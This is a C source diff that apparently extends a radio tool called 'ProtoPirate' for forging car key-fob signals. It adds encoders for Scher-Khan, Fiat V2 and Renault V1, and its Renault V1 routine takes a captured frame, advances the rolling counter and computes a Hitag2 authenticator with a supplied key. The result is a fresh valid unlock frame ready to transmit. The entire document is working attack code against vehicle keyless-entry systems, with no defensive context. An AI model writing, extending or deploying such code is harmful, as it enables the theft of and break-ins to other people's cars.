@@ -25,6 +25,12 @@
 #include "subghz_keeloq.h"
 #include "subghz_kia_v6_encoder.h"
 #include "subghz_vag_encoder.h"
+#include "subghz_scher_khan.h"
+#include "subghz_fiat_v2.h"
+#include "subghz_renault_v1_encoder.h"
+#include "subghz_renault_v1_bruteforce.h"
+#include "subghz_hitag2_hell.h"
+#include "subghz_hitag2_keys.h"
 #include "subghz_protopirate_keys_builtin.h"
 #include "subghz_blocks_math.h"
 #include <string.h>
@@ -57,10 +63,13 @@ const SubGhzProtoPirateDef subghz_proto_pirate_catalog[] = {
     [SubGhzProtoPirate_KiaV4]       = { SubGhzProtoPirate_KiaV4,       "Kia V4",        400,  800, 68, false },
     [SubGhzProtoPirate_KiaV5]       = { SubGhzProtoPirate_KiaV5,       "Kia V5",        400,  800, 67, true  },
     [SubGhzProtoPirate_FiatV1]      = { SubGhzProtoPirate_FiatV1,      "Fiat V1",       250,  500, 104, false },
+    [SubGhzProtoPirate_RenaultV1]   = { SubGhzProtoPirate_RenaultV1,   "Renault V1",    125,  250, 88,  true  },
 
     /* --- Keystore-gated (AES) --- */
     [SubGhzProtoPirate_KiaV6]       = { SubGhzProtoPirate_KiaV6,       "Kia V6",        200,  400, 144, true  },
     [SubGhzProtoPirate_VAG]         = { SubGhzProtoPirate_VAG,         "VAG",           300,  600, 96, true  },
+    [SubGhzProtoPirate_ScherKhan]   = { SubGhzProtoPirate_ScherKhan,   "Scher-Khan",    750, 1100, 51, false },
+    [SubGhzProtoPirate_FiatV2]      = { SubGhzProtoPirate_FiatV2,      "Fiat V2",       210,  420, 112, true  },
 };
 
 const uint8_t subghz_proto_pirate_catalog_count =
@@ -2702,8 +2711,11 @@ static uint32_t encode_fiat_v1(const SubGhzKeyParams *params,
 
     uint8_t key[6];
     for (int i = 0; i < 6; i++) {
-        key[i] = params->extra[i];
+        key[i] = params->hitag2_key_present ? params->hitag2_key[i]
+                                            : params->extra[i];
     }
+    if (params->hitag2_key_present)
+        epoch = params->hitag2_epoch;
     if (key[0] == 0 && key[1] == 0 && key[2] == 0 && key[3] == 0 && key[4] == 0 && key[5] == 0) {
         memcpy(key, fiat_v1_default_key, 6);
     }
@@ -2866,6 +2878,60 @@ static uint32_t upload_to_pairs(const subghz_upload_entry_t *up, uint32_t n,
     return idx;
 }
 
+static uint32_t encode_renault_v1(const SubGhzKeyParams *params,
+                                  SubGhzRawPair *out, uint32_t max_pairs,
+                                  uint8_t reps)
+{
+    uint8_t frame[RENAULT_V1_BF_FRAME_BYTES];
+    subghz_renault_v1_bf_frame_from_capture(
+        frame, params->key_value,
+        ((uint32_t)params->extra[0] << 16) |
+        ((uint32_t)params->extra[1] << 8) | params->extra[2]);
+    if (params->hitag2_key_present)
+    {
+        uint32_t serial;
+        uint16_t captured_counter;
+        uint8_t captured_button;
+        subghz_renault_v1_bf_unpack_frame(frame, &serial, &captured_button,
+                                          &captured_counter, NULL);
+        const uint16_t next = params->cnt_present
+                                  ? (uint16_t)(params->cnt + 1u)
+                                  : (uint16_t)(captured_counter + 1u);
+        const uint16_t counter = next & 0x03FFu;
+        const uint32_t epoch = (params->hitag2_epoch + (next >> 10)) &
+                               HITAG2_KEY_EPOCH_MASK;
+        const uint8_t button = params->btn ? (uint8_t)params->btn
+                                           : captured_button;
+        const uint32_t hop = subghz_hitag2_hell_authenticator(
+            subghz_hitag2_key_from_bytes(params->hitag2_key), serial,
+            (epoch << 10) | counter, button);
+        frame[4] = (uint8_t)((button << 4) | ((counter >> 6) & 0x0Fu));
+        frame[5] = (uint8_t)(((counter & 0x3Fu) << 2) | (hop >> 30));
+        frame[6] = (uint8_t)(hop >> 22);
+        frame[7] = (uint8_t)(hop >> 14);
+        frame[8] = (uint8_t)(hop >> 6);
+        frame[9] = (uint8_t)((frame[9] & 0x03u) | (hop << 2));
+        frame[10] = 0;
+        for (uint8_t i = 0; i < 10; i++)
+            frame[10] ^= frame[i];
+    }
+
+    uint64_t key = 0;
+    for (uint8_t i = 0; i < 8; i++)
+        key = (key << 8) | frame[i];
+    const uint32_t key2 = ((uint32_t)frame[8] << 16) |
+                          ((uint32_t)frame[9] << 8) | frame[10];
+    subghz_upload_entry_t *upload = malloc(
+        RENAULT_V1_UPLOAD_CAPACITY * sizeof(*upload));
+    if (!upload)
+        return 0;
+    const uint32_t n = subghz_renault_v1_build_upload(
+        upload, RENAULT_V1_UPLOAD_CAPACITY, key, key2);
+    const uint32_t written = n ? upload_to_pairs(upload, n, out, max_pairs, reps) : 0;
+    free(upload);
+    return written;
+}
+
 /**
  * Kia V6 encoder: AES-128-encrypted rolling code.
  *
@@ -3005,9 +3071,13 @@ static const ProtoPirateEncodeFn encode_table[SubGhzProtoPirate_Count] = {
     [SubGhzProtoPirate_FiatV1]      = encode_fiat_v1,
     [SubGhzProtoPirate_KiaV6]       = encode_kia_v6,
     [SubGhzProtoPirate_VAG]         = encode_vag,
+    [SubGhzProtoPirate_ScherKhan]   = subghz_scher_khan_encode,
+    [SubGhzProtoPirate_FiatV2]      = subghz_fiat_v2_encode,
+    [SubGhzProtoPirate_RenaultV1]   = encode_renault_v1,
 };
 
-static uint32_t required_pairs_for_id(SubGhzProtoPirateId id, uint8_t reps)
+static uint32_t required_pairs_for_id(SubGhzProtoPirateId id, uint8_t reps,
+                                      const SubGhzKeyParams *params)
 {
     switch (id) {
     case SubGhzProtoPirate_KiaV7:
@@ -3072,6 +3142,12 @@ static uint32_t required_pairs_for_id(SubGhzProtoPirateId id, uint8_t reps)
         return KIA_V6_MAX_PAIRS_PER_BURST * reps;
     case SubGhzProtoPirate_VAG:
         return VAG_MAX_PAIRS_PER_BURST * reps;
+    case SubGhzProtoPirate_ScherKhan:
+        return subghz_scher_khan_required_pairs(params, reps);
+    case SubGhzProtoPirate_FiatV2:
+        return subghz_fiat_v2_required_pairs(params, reps);
+    case SubGhzProtoPirate_RenaultV1:
+        return (RENAULT_V1_UPLOAD_CAPACITY / 2u) * reps;
     default:
         return 0;
     }
@@ -3106,5 +3182,5 @@ uint32_t subghz_proto_pirate_required_pairs(const SubGhzKeyParams *params,
     if (id < 0 || (size_t)id >= SubGhzProtoPirate_Count)
         return 0;
 
-    return required_pairs_for_id(id, repetitions);
+    return required_pairs_for_id(id, repetitions, params);
 }
